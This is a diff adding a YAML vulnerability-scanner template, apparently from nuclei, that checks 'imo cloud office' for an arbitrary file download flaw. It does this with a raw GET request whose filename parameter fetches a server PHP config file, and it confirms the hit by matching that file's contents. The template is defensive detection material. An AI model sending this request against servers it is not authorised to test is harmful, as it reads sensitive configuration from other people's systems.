@@ -1,0 +1,41 @@
+id: imo-file-download
+name: IMO - Arbitrary File Download
+author: ritikchaddha
+severity: high
+description: The imo cloud office can read system sensitive files because the filename parameter of the /file/Placard/upload/Imo_DownLoadUI.php page is not strictly filtered.
+tags:
+- imo
+- file-download
+- vuln
+- nuclei
+references:
+- https://forum.butian.net/article/214
+info:
+  cwe-id: CWE-200
+  imported-from: nuclei
+requests:
+- raw:
+  - 'GET /file/Placard/upload/Imo_DownLoadUI.php?cid=1&uid=1&type=1&filename=/OpenPlatform/config/kdBind.php HTTP/1.1
+
+    Host: {{Host}}
+
+
+    '
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    condition: and
+    words:
+    - <?php
+    - $bindInfo = array
+  - type: word
+    condition: and
+    part: header
+    words:
+    - application/octet-stream
+    - filename=/home/www
+    case-insensitive: true
+  - type: status
+    status:
+    - 200
